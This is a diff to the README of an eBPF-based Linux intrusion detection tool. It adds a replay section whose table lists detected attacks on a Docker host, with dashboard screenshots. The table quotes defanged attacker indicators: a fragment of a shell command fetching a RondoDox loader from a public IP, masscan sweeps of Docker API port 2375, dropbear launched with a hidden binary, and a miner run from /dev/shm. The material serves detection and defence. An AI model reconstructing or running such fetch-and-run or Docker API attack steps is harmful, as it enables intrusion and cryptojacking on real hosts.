@@ -15,6 +15,10 @@ eBPF probe ──> hourly JSON logs ──> orchestrator ──> communities ─
 The model can only add alerts. It reads the graph through read-only tools, and a
 benign verdict never removes a rule alert unless you turn suppression on.
 
+![The dashboard: a botnet dropper that only memory of exited processes brought back](docs/images/case_recall.png)
+
+*One case from [Example: two days, replayed](#example-two-days-replayed).*
+
 ## Contents
 
 | Path | What it is |
@@ -30,6 +34,7 @@ benign verdict never removes a rule alert unless you turn suppression on.
 | `config/` | The rule set (`rules.json`), and the formats of the rule file and the JIT allowlist (`*.example.*`). |
 | `scripts/` | `build_atomic_rules.py`, which builds `config/rules.json`, and the list of everyday commands it uses to drop noisy rules; `jit_allowlist.py`, which writes the JIT allowlist of a host. |
 | `assets/` | Two pinned JavaScript libraries used by the graph file the orchestrator writes. |
+| `docs/images/` | Dashboard screenshots used in this README. |
 | `docs/TETHER-15_Dataset_Description_and_Ground_Truth.pdf` | Description and ground truth of TETHER-15, a dataset of 15 real-world Linux intrusions recorded with this collector. |
 
 ## Requirements
@@ -382,6 +387,46 @@ python3 kexdr_dashboard.py --db replay.db --report replay.html --logs TETHER-15
 `--final` closes every community at the end of the input. Add `--host-ip` with the
 address of the host that recorded the logs, so that its inbound and outbound flows are
 told apart.
+
+## Example: two days, replayed
+
+The screenshots come from an earlier deployment on an internet-facing Linux host that
+runs Docker. Its archived report covers parts of two days (2026-01-15 and 2026-02-13):
+33,398 entities in 171 communities. Each community was filed again in a fresh store,
+and its rule marks were re-evaluated with the current rule set; the setuid signals were
+kept as recorded. Each community was then triaged from its packed excerpt, the same
+JSON the triage stage sends to the model. Here an LLM (Claude) read the excerpts and
+returned the verdicts, standing in for a served model. In the screenshots the host's
+address is hidden and public addresses are defanged.
+
+The rules raised 8 alerts and the model 4 more, 12 in all:
+
+| Case | Flagged by | Verdict | What it shows |
+|---|---|---|---|
+| `sh -qO- http://45.92.1[.]50/rondo.dau.sh?` | recall, memory; hint | malicious, 0.90 (escalated) | Two exited processes, restored by *Hippocampus*, that fetched a RondoDox loader and saved it as a hidden file. Without recall the community is routine cloud-init and apt work. |
+| `sh 777 logicdr.sh` | rule (T1548); hints | malicious, 0.95 (alert confirmed) | A container runs `masscan` over /16 ranges for port 2375, starts `dropbear -c /usr/bin/.update`, and installs `S99backup*` init scripts: a Docker API worm. |
+| `next-server (v1 -c /dev/shm/lrt &` | recall, network; hint | malicious, 0.90 (escalated) | A renamed process runs from `/dev/shm`, receives an XMRig-style config and talks to many addresses. |
+| `wget` | rule (T1548); hint | malicious, 0.85 (alert confirmed) | A container logs in to a mining pool over Stratum JSON-RPC. |
+| `193.142.147[.]209` (two cases) | recall, network | malicious, 0.80 and 0.85 (escalated) | One address lists containers through the exposed Docker API, uploads a tar into one and creates exec instances. |
+| `sshd`, `runc`, `nc` (two), `uname`, `systemd` | rule (T1548) | benign (alerts kept) | Privilege separation, container starts, health checks and cron jobs. With suppression off, the alerts stay. |
+
+Two communities were judged inconclusive: requests to a Next.js app and to a PHP
+build known to ship a backdoor, with no process activity in the excerpt. The other 157
+were benign; most are internet scanners and SSH password guessing.
+
+The worm, drawn as **Links**. Red rings are rule marks, dotted amber rings are hints
+(priority only), and green dashed links were restored from memory:
+
+![The Docker API worm, drawn as Links](docs/images/case_worm.png)
+
+A case with no process at all, in the dark theme and drawn as a **Timeline**; the
+selected flow shows its captured traffic:
+
+![Docker API use from outside, drawn as a Timeline in the dark theme](docs/images/case_dockerapi_dark.png)
+
+The **Whole graph** view lists every community, flagged or not:
+
+![The Whole graph view](docs/images/whole_graph.png)
 
 ## Self-test
 
